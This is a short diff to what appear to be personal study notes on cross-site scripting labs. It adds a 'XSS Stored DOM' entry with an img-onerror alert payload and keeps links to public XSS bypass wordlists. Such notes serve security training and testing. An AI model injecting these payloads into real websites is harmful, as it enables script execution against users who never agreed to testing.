@@ -30,6 +30,10 @@ Reflected XSS into a JavaScript string with angle brackets and double quotes HTM
 
 
 
+XSS Stored DOM
+<><img src=1 onerror=alert(1)>
+
+
 bypass strong wordlists
 https://github.com/danielmiessler/SecLists/blob/master/Fuzzing/XSS/human-friendly/XSS-Bypass-Strings-BruteLogic.txt
 https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/Intruders/IntrudersXSS.txt
